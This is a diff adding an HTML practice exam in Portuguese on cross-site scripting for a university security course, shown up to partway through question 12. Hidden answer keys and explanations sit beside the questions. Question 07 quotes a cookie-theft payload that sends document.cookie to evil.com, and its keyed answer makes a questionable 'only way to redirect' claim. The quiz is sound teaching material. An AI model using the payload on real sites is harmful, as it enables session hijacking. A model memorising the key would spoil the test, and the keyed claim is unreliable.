@@ -1,0 +1,658 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<title>Simulado por Tema 07 — XSS — Segurança da Informação</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<script>
+  tailwind.config = {
+    theme: {
+      extend: {
+        fontFamily: { mono: ['ui-monospace', 'SFMono-Regular', 'Menlo', 'monospace'] }
+      }
+    }
+  }
+</script>
+<style>
+  body { font-family: -apple-system, BlinkMacSystemFont, "Helvetica Neue", Arial, sans-serif; }
+  pre { white-space: pre-wrap; }
+</style>
+</head>
+<body class="bg-neutral-50 text-neutral-900">
+
+<nav class="fixed top-0 left-0 h-screen w-52 bg-neutral-900 text-neutral-300 p-4 overflow-y-auto z-20 text-sm">
+  <p class="text-xs uppercase tracking-wide text-neutral-500 mb-3">Simulados por tema (15 questões)</p>
+  <a href="simulado-tema-01-motivacao.html" class=" block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 01 — Motivação e panorama</a>
+  <a href="simulado-tema-02-protocolo-http.html" class=" block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 02 — Protocolo HTTP</a>
+  <a href="simulado-tema-03-criptografia-https.html" class=" block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 03 — Criptografia e HTTPS</a>
+  <a href="simulado-tema-04-gerenciamento-sessao.html" class=" block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 04 — Gerenciamento de sessão</a>
+  <a href="simulado-tema-05-autenticacao.html" class=" block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 05 — Autenticação</a>
+  <a href="simulado-tema-06-controle-acesso.html" class=" block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 06 — Controle de acesso</a>
+  <a href="simulado-tema-07-xss.html" class="bg-red-800 text-white block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Tema 07 — XSS</a>
+  <p class="text-xs uppercase tracking-wide text-neutral-500 mt-4 mb-2">Simulados mistos (01-07)</p>
+  <a href="simulado-treino-01-aulas-01-06.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Treino 01</a>
+  <a href="simulado-treino-02-aulas-01-06.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Treino 02</a>
+  <a href="simulado-treino-03-aulas-01-06.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Treino 03</a>
+  <a href="simulado-treino-04-aulas-01-07.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Treino 04</a>
+  <a href="simulado-treino-05-aulas-01-07.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">Treino 05</a>
+  <p class="text-xs uppercase tracking-wide text-neutral-500 mt-4 mb-2">Gabaritos reais</p>
+  <a href="simulado-2025-1.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">2025.1</a>
+  <a href="simulado-2025-2.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">2025.2</a>
+  <a href="simulado-2026-1.html" class="block px-2 py-1.5 rounded mb-1 hover:bg-neutral-800">2026.1</a>
+</nav>
+
+<div class="ml-52">
+<div class="max-w-3xl mx-auto px-6 py-10">
+
+  <table class="w-full border border-neutral-400 text-sm mb-6">
+    <tr class="bg-neutral-200">
+      <td class="border border-neutral-400 px-2 py-1 font-bold" colspan="2">AVALIAÇÃO — SIMULADO POR TEMA 07 — XSS</td>
+    </tr>
+    <tr>
+      <td class="border border-neutral-400 px-2 py-1"><b>DISCIPLINA:</b> Segurança da Informação</td>
+      <td class="border border-neutral-400 px-2 py-1"><b>UNIDADE:</b> AV1 (simulado de treino, foco único no tema 07)</td>
+    </tr>
+    <tr>
+      <td class="border border-neutral-400 px-2 py-1"><b>PROFESSOR(A):</b> Henrique Ferraz Arcoverde</td>
+      <td class="border border-neutral-400 px-2 py-1"><b>INSTITUIÇÃO:</b> CESAR School — 2026.2</td>
+    </tr>
+  </table>
+
+  <div class="text-sm mb-6 space-y-1">
+    <p class="font-bold">Atenção (mergulho fundo num tema só, tamanho maior que a prova real):</p>
+    <ul class="list-disc pl-6">
+      <li>Nota máxima: <b>10,0 pontos</b> (15 questões, peso normalizado — cada questão vale o mesmo, a nota final é sempre sobre 10).</li>
+      <li>Duração: <b>1h</b> — o cronômetro abaixo começa quando você clicar em "Começar".</li>
+      <li>Questões <b>V/F</b> (5 afirmações cada): marcar <b>qualquer</b> afirmação errada <b>zera a questão inteira</b>. Deixar em branco não zera nada, só custa o ponto daquela afirmação específica.</li>
+      <li>Questões <b>objetivas</b> (múltipla escolha, 5 alternativas): só uma alternativa é correta — tudo ou nada, sem crédito parcial.</li>
+      <li>Todas as 15 perguntas cobrem apenas a nota 07 XSS — taxonomia client/server-side, refletido/persistido/DOM-based, sequestro de sessão, HTML Entities/CERN, casos reais (Google 2018, Samy Kamkar).</li>
+      <li>Sem consulta a material. Sem IA.</li>
+    </ul>
+  </div>
+
+  <div id="pre-exam" class="mb-8 text-center">
+    <button id="start-btn" class="bg-red-800 text-white px-6 py-2 rounded font-bold hover:bg-red-900">Começar simulado (1h)</button>
+  </div>
+
+  <div id="timer-bar" class="hidden sticky top-0 bg-neutral-50 border-b border-neutral-300 py-2 mb-6 flex justify-between items-center z-10">
+    <span class="font-mono text-lg" id="timer">60:00</span>
+    <span class="text-sm text-neutral-500">Nota atual não é exibida até você entregar</span>
+  </div>
+
+  <form id="exam-form" class="hidden space-y-10">
+
+<!-- Q02 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q1" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 01 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q1" value="A"> A) XSS refletido ocorre quando o payload enviado numa única requisição é devolvido sem tratamento na mesma resposta HTTP, exigindo que a vítima siga um link malicioso preparado pelo atacante.</label>
+        <label class="block"><input type="radio" name="q1" value="B"> B) XSS refletido não depende de nenhuma ação da vítima, pois o payload já está armazenado no servidor.</label>
+        <label class="block"><input type="radio" name="q1" value="C"> C) XSS refletido é sempre menos perigoso que qualquer outro tipo de vulnerabilidade web, pois o navegador bloqueia automaticamente scripts refletidos.</label>
+        <label class="block"><input type="radio" name="q1" value="D"> D) O sequestro de sessão via XSS refletido só é possível se a aplicação usar HTTP em vez de HTTPS.</label>
+        <label class="block"><input type="radio" name="q1" value="E"> E) XSS refletido exige que o atacante tenha acesso prévio a uma conta autenticada na aplicação vulnerável.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">XSS refletido exige que a vítima siga um link (B inverte — isso descreveria persistido). O navegador não bloqueia scripts refletidos automaticamente (C é falso). HTTPS não impede XSS — o cookie ainda é acessível via JS se não tiver HttpOnly (D é falso). O atacante não precisa de conta alguma, só que a aplicação reflita o parâmetro sem escapar (E é falso).</div>
+    </div>
+
+<!-- Q08 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q2" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 02 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) XSS persistido envolve pelo menos duas requisições — uma que planta o payload na aplicação, e outra, de outro usuário, que apenas o recebe.</p>
+        <label><input type="radio" name="q2-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q2-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Diferença estrutural em relação ao refletido: no persistido, o momento em que o payload é plantado (o atacante cadastra o dado) e o momento em que ele é consumido (a vítima acessa depois) são dois eventos separados no tempo — não uma única troca requisição-resposta.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>B) XSS persistido só é explorável se a vítima clicar em um link malicioso especialmente preparado pelo atacante.</p>
+        <label><input type="radio" name="q2-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q2-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Essa dependência de link é do REFLETIDO. No persistido, o payload já está salvo e é servido a qualquer visitante.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>C) Todo ataque possível via XSS refletido também é possível via XSS persistido — o que muda é apenas a forma de entrega do payload até a vítima.</p>
+        <label><input type="radio" name="q2-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q2-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Frase quase literal do slide oficial: a falha de fundo (ausência de encoding de saída) é exatamente a mesma nos dois tipos — o que muda é só o canal de entrega do payload até a vítima (um link forjado vs. um dado já salvo que qualquer um acessa).</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>D) A mitigação central contra XSS é converter caracteres especiais em entidades HTML (como '&lt;' em '&amp;lt;') na saída dos dados, não filtrar a entrada.</p>
+        <label><input type="radio" name="q2-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q2-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">É a correção central ensinada em aula: converter os caracteres especiais em entidades HTML no momento em que o servidor devolve o dado ao cliente, garantindo que ele seja sempre exibido como texto — nunca interpretado como marcação, não importa o que o usuário tenha digitado.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>E) Bloquear ou filtrar palavras como '&lt;script&gt;' na entrada do usuário é uma mitigação suficiente e definitiva contra XSS.</p>
+        <label><input type="radio" name="q2-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q2-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Filtro de entrada é sempre contornável (outras tags/eventos) e não resolve dado já salvo antes do filtro existir.</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+<!-- Q05 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q3" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 03 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q3" value="A"> A) XSS DOM-based pode ocorrer inteiramente no navegador da vítima, sem que o payload malicioso jamais seja enviado ao servidor da aplicação.</label>
+        <label class="block"><input type="radio" name="q3" value="B"> B) XSS DOM-based ocorre exclusivamente no lado do servidor, antes da resposta HTTP ser gerada.</label>
+        <label class="block"><input type="radio" name="q3" value="C"> C) XSS DOM-based é, por definição, impossível de ocorrer em aplicações modernas que usam JavaScript no lado do cliente.</label>
+        <label class="block"><input type="radio" name="q3" value="D"> D) XSS DOM-based exige necessariamente que o servidor armazene o payload malicioso em um banco de dados.</label>
+        <label class="block"><input type="radio" name="q3" value="E"> E) XSS DOM-based é idêntico ao XSS refletido, apenas com um nome diferente.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">DOM-based ocorre no CLIENTE, não no servidor (B inverte). É justamente uma categoria específica de apps client-side-heavy, não impossível nelas (C é falso). Não depende de armazenamento (D é falso, isso seria persistido). É uma categoria distinta do refletido — o servidor pode nunca ver o payload (E é falso).</div>
+    </div>
+
+<!-- Q10 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q4" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 04 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) A causa raiz do XSS é o navegador confiar em dados vindos do servidor sem que estes tenham sido corretamente tratados/codificados.</p>
+        <label><input type="radio" name="q4-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q4-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Causa raiz do XSS — o navegador executa como legítimo um dado que o servidor deveria ter escapado.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>B) CSRF e XSS compartilham exatamente a mesma causa raiz, apenas com nomes diferentes.</p>
+        <label><input type="radio" name="q4-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q4-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Questão real de prova (AV1 2024.1, Q04) — a afirmação é FALSA. Causas opostas: XSS = navegador confia no servidor; CSRF = servidor confia no navegador.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>C) A causa raiz do CSRF é o servidor confiar que uma requisição chegando com o cookie de sessão correto foi de fato intencional do usuário.</p>
+        <label><input type="radio" name="q4-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q4-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Causa raiz do CSRF — o navegador anexa cookies automaticamente, e o servidor confia demais nisso.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>D) Um ataque de CSRF, isoladamente, permite ao atacante ler a resposta da requisição forjada, da mesma forma que um XSS permite ler o conteúdo da página.</p>
+        <label><input type="radio" name="q4-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q4-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">CSRF é "blind" por construção — a Same-Origin Policy impede ler a resposta. XSS não tem essa limitação.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>E) Um XSS bem-sucedido pode fazer tudo que um CSRF faria (disparar uma ação em nome da vítima) e também ler a resposta, algo que o CSRF isolado não consegue.</p>
+        <label><input type="radio" name="q4-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q4-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Resposta da questão real de prova (AV1 2023.1, Q07): não é via de mão dupla — XSS engloba o que CSRF faz e mais, o inverso não vale.</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+<!-- Q01 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q5" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 05 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q5" value="A"> A) Uma das formas mais eficazes de mitigar XSS é codificar adequadamente a saída de dados não confiáveis antes de inseri-los no HTML, evitando que sejam interpretados como código executável.</label>
+        <label class="block"><input type="radio" name="q5" value="B"> B) XSS é um ataque que afeta apenas o servidor, permitindo execução remota de comandos no sistema operacional.</label>
+        <label class="block"><input type="radio" name="q5" value="C"> C) XSS só pode ser explorado se o atacante tiver credenciais válidas na aplicação.</label>
+        <label class="block"><input type="radio" name="q5" value="D"> D) O uso de HTTPS impede ataques de XSS, já que os dados trafegam criptografados entre cliente e servidor.</label>
+        <label class="block"><input type="radio" name="q5" value="E"> E) A única forma de mitigar XSS é bloquear todas as entradas de usuários, impedindo qualquer dado dinâmico na aplicação.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">Questão real de prova (simulado AV1 2025.2, Q02). XSS é client-side, não server-side (B falso). Não exige credenciais — só que a aplicação reflita/persista o dado sem escapar (C falso). HTTPS cifra o transporte, não impede execução de script no navegador (D falso). Bloquear toda entrada dinâmica não é mitigação viável nem é o que se recomenda — a resposta certa é codificar a SAÍDA (E falso).</div>
+    </div>
+
+<!-- Q10 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q6" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 06 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) Um comentário persistido em um banco de dados contendo JavaScript malicioso pode levar a um XSS armazenado (persistido).</p>
+        <label><input type="radio" name="q6-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q6-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Exemplo clássico de armazenado — mesmo padrão do walkthrough do slide (blog.php).</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>B) XSS armazenado só é explorável quando a vítima clica em um link especialmente preparado pelo atacante.</p>
+        <label><input type="radio" name="q6-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q6-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Questão real de prova (simulado AV1 2026.1, Q09). Essa dependência de link é característica do REFLETIDO. No armazenado, o payload já está salvo e é servido a qualquer visitante.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>C) DOM-based XSS ocorre exclusivamente no servidor, antes da resposta HTTP ser enviada ao cliente.</p>
+        <label><input type="radio" name="q6-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q6-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">É o oposto: DOM-based ocorre inteiramente no CLIENTE, via JavaScript, muitas vezes sem nunca passar pelo servidor.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>D) XSS refletido ocorre quando a carga maliciosa enviada na requisição é imediatamente refletida na resposta.</p>
+        <label><input type="radio" name="q6-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q6-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Definição de refletido, confirmada pelo walkthrough do slide (buscar.do?busca=): o valor enviado na requisição volta imediatamente na mesma resposta, sem passar por armazenamento.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>E) Uma vulnerabilidade de XSS DOM-based já foi documentada até na própria página de busca do Google (2018), demonstrando que a falha pode ocorrer mesmo em produtos com grande investimento em segurança.</p>
+        <label><input type="radio" name="q6-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q6-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Caso real citado no slide oficial (Masato Kinugawa, referenciado no vídeo do canal LiveOverflow).</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+<!-- Q08 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q7" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 07 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q7" value="A"> A) No payload window.location='https://evil.com/a.php?c='+document.cookie, a atribuição a window.location dispara uma nova navegação — essa é a única forma de redirecionar via JavaScript, já que não existe nenhum comando fora do protocolo HTTP para isso.</label>
+        <label class="block"><input type="radio" name="q7" value="B"> B) document.cookie, nesse payload, retorna os cookies do domínio evil.com, não do domínio onde o script foi injetado.</label>
+        <label class="block"><input type="radio" name="q7" value="C"> C) O atributo HttpOnly em um cookie impede completamente que esse payload específico funcione, corrigindo a vulnerabilidade de XSS subjacente.</label>
+        <label class="block"><input type="radio" name="q7" value="D"> D) Esse payload só funciona se a vítima estiver usando uma rede Wi-Fi pública, pois depende de interceptação de tráfego de rede.</label>
+        <label class="block"><input type="radio" name="q7" value="E"> E) A requisição final para evil.com/a.php é originada pelo servidor da aplicação vulnerável, não pelo navegador da vítima.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">document.cookie reflete o DOM de onde o script está rodando — o domínio vulnerável, não evil.com (B falso). HttpOnly só neutraliza ESSE payload, não corrige o XSS (C falso). Não depende de rede pública — é client-side puro (D falso). A requisição é disparada pelo NAVEGADOR DA VÍTIMA, não pelo servidor (E falso).</div>
+    </div>
+
+<!-- Q09 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q8" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 08 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) O atributo HttpOnly, se ativo, impede que document.cookie inclua aquele cookie específico — mas isso neutraliza só essa forma de exploração, não corrige a vulnerabilidade de XSS em si.</p>
+        <label><input type="radio" name="q8-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q8-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">HttpOnly bloqueia só a LEITURA daquele cookie via JavaScript — o XSS em si (a falha de encoding de saída que permitiu o script rodar) continua lá, disponível pra qualquer payload que não dependa de ler o cookie.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>B) Existe um framework real, o BeEF (Browser Exploitation Framework), projetado para explorar XSS de forma mais completa, permitindo ao atacante navegar como a vítima mesmo sem o valor do cookie de sessão.</p>
+        <label><input type="radio" name="q8-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q8-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">BeEF mantém o script injetado rodando no navegador da vítima e deixa o atacante disparar ações completas através dele (requisições, leitura de respostas) — nunca precisa do valor bruto do cookie, por isso continua funcionando mesmo com HttpOnly ativo.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>C) Phishing é a própria vulnerabilidade de XSS — os dois termos descrevem exatamente o mesmo problema técnico.</p>
+        <label><input type="radio" name="q8-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q8-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Phishing é só a técnica de entrega/engano — o bug mora na aplicação vulnerável, independente da técnica usada pra entregar o link.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>D) A causa raiz do XSS é um problema de validação de saída, não de entrada — o backend não interpreta HTML como código; o problema surge quando o servidor devolve o dado ao cliente sem diferenciar o que deve ser exibido do que deve ser interpretado.</p>
+        <label><input type="radio" name="q8-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q8-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">O backend nunca interpreta HTML como código — ele só manipula texto. O problema nasce no momento em que o servidor devolve esse texto ao navegador sem indicar que deveria ser tratado como dado, não como marcação a ser executada.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>E) A invenção do mecanismo de HTML Entities remonta aos primórdios da web no CERN, quando tentar exibir a própria tag &lt;html&gt; como texto de exemplo numa página HTML fez o navegador interpretá-la como código real em vez de dado a ser exibido.</p>
+        <label><input type="radio" name="q8-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q8-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">No CERN, o navegador interpretou a tag de exemplo como marcação real em vez de texto a ser exibido — o mesmo problema estrutural do XSS décadas depois: o navegador não distingue dado de código sozinho, precisa de um sinal explícito (a entidade HTML) pra saber que aquilo é só texto.</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+<!-- Q06 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q9" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 09 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q9" value="A"> A) No caso real do Google (2018), a lógica de sugestão de busca (autocomplete) rodava no lado cliente — uma otimização introduzida por um engenheiro específico gerou um bug de XSS DOM-based que ficou ativo por cerca de 4 meses na página inicial do Google.</label>
+        <label class="block"><input type="radio" name="q9" value="B"> B) O bug de 2018 no Google foi uma vulnerabilidade de XSS persistido, decorrente de comentários de usuários não sanitizados.</label>
+        <label class="block"><input type="radio" name="q9" value="C"> C) O caso do Google de 2018 nunca foi corrigido, permanecendo uma vulnerabilidade conhecida e não tratada até hoje.</label>
+        <label class="block"><input type="radio" name="q9" value="D"> D) Em uma arquitetura SPA (Single Page Application), é sempre o backend que monta o HTML completo a cada interação do usuário, assim como no modelo tradicional.</label>
+        <label class="block"><input type="radio" name="q9" value="E"> E) XSS DOM-based exige que o servidor participe ativamente incluindo o payload na resposta HTTP, assim como ocorre no XSS refletido.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">O Google 2018 foi DOM-based (autocomplete client-side), não persistido (B falso). Foi corrigido em ~2h depois de reportado (C falso). Em SPA é o CLIENTE que monta o conteúdo a partir de dados/JSON, não o backend a cada interação (D inverte). DOM-based é definido justamente por o servidor NUNCA ver o payload (E inverte).</div>
+    </div>
+
+<!-- Q07 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q10" data-type="vf" data-weight="1.0">
+      <p class="font-bold mb-2">QUESTÃO 10 — 07 XSS (1,0 ponto, V/F — qualquer erro zera)</p>
+      <div class="item" data-correct="V">
+        <p>A) O worm de Samy Kamkar no MySpace (2005) se espalhou de poucos perfis para mais de um milhão de "amigos" em cerca de 24 horas, forçando o site a sair do ar.</p>
+        <label><input type="radio" name="q10-1" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q10-1" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Narrativa do caso, exibida em vídeo na aula (áudio original degradado, mas o crescimento exponencial de "amigos" e a queda do site foram confirmados).</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>B) Samy Kamkar, sendo menor de idade à época do ataque, recebeu como consequência legal prestação de serviço comunitário, em vez de uma pena maior.</p>
+        <label><input type="radio" name="q10-2" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q10-2" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Detalhe pessoal do caso, narrado por ele mesmo em vídeo.</div>
+      </div>
+      <div class="item mt-3" data-correct="F">
+        <p>C) A invenção do mecanismo de HTML Entities não tem relação com a origem histórica da própria linguagem HTML no CERN — é uma técnica moderna, criada especificamente para conter ataques de XSS.</p>
+        <label><input type="radio" name="q10-3" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q10-3" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">HTML Entities nasceu junto com a própria web no CERN, décadas antes do conceito de XSS existir.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>D) Assim como no problema resolvido pelas HTML Entities no CERN, a causa estrutural do XSS é o navegador não conseguir diferenciar o que é dado (para exibir) do que é código (para interpretar).</p>
+        <label><input type="radio" name="q10-4" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q10-4" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Mesmo problema estrutural, décadas de distância.</div>
+      </div>
+      <div class="item mt-3" data-correct="V">
+        <p>E) O caso do worm de Samy Kamkar está historicamente conectado a uma falha de geração de token de sessão do PHP identificada anos antes (2001), que só foi demonstrada na prática por ele em 2010.</p>
+        <label><input type="radio" name="q10-5" value="V"> V</label>
+        <label class="ml-4"><input type="radio" name="q10-5" value="F"> F</label>
+        <div class="item-exp hidden text-xs text-neutral-600 mt-1">Conexão feita explicitamente em aula entre os dois tópicos.</div>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+    </div>
+
+    <!-- Q11 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q11" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 11 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q11" value="A"> A) SQL, comandos de sistema operacional, template engines, GraphQL, SMTP e XML são exemplos citados de injeção do lado do SERVIDOR, pois o atacante manipula a geração de código executado pelo backend — diferente do XSS, que é injeção do lado do cliente.</label>
+        <label class="block"><input type="radio" name="q11" value="B"> B) GraphQL e SMTP são exemplos de injeção do lado do cliente, executados diretamente pelo navegador da vítima.</label>
+        <label class="block"><input type="radio" name="q11" value="C"> C) A única diferença entre injeção client-side e server-side é o tamanho do payload injetado, não quem o executa.</label>
+        <label class="block"><input type="radio" name="q11" value="D"> D) Comandos de sistema operacional só podem ser injetados através de vulnerabilidades de XSS, nunca de forma independente.</label>
+        <label class="block"><input type="radio" name="q11" value="E"> E) Template engines não são um vetor válido de injeção de código do lado do servidor, pois processam apenas HTML estático.</label>
+      </div>
+      <div class="explanation hidden mt-3 text-sm bg-neutral-100 p-3 rounded"></div>
+      <div class="exp-text hidden">A distinção central é quem processa o código injetado — servidor (SQL, SO, templates, GraphQL, SMTP, XML) ou navegador (HTML/CSS/JS, o caso do XSS).</div>
+    </div>
+
+    <!-- Q12 -->
+    <div class="question border border-neutral-300 rounded p-4" data-qid="q12" data-type="mc" data-weight="1.0" data-correct="A">
+      <p class="font-bold mb-2">QUESTÃO 12 — 07 XSS (1,0 ponto, objetiva)</p>
+      <div class="space-y-1">
+        <label class="block"><input type="radio" name="q12" value="A"> A) Ao investigar uma suspeita de XSS, testar primeiro com uma tag HTML inofensiva (como uma tag de negrito) e observar se ela é renderizada como formatação, em vez de aparecer como texto literal, já evidencia ausência de codificação de saída — mesmo sem ainda ter demonstrado execução de JavaScript.</label>
+        <label class="block"><input type="radio" name="q12" value="B"> B) Só existe evidência de uma vulnerabilidade de injeção quando se consegue efetivamente executar um script malicioso — a interpretação de outras tags HTML não conta como indício de falha.</label>
+        <label class="block"><input type="radio" name="q12" value="C"> C) Se o valor devolvido pela aplicação é idêntico, caractere por caractere, ao que foi enviado, sem nenhuma tag sendo interpretada, isso já comprova a existência de uma vulnerabilidade de XSS.</label>
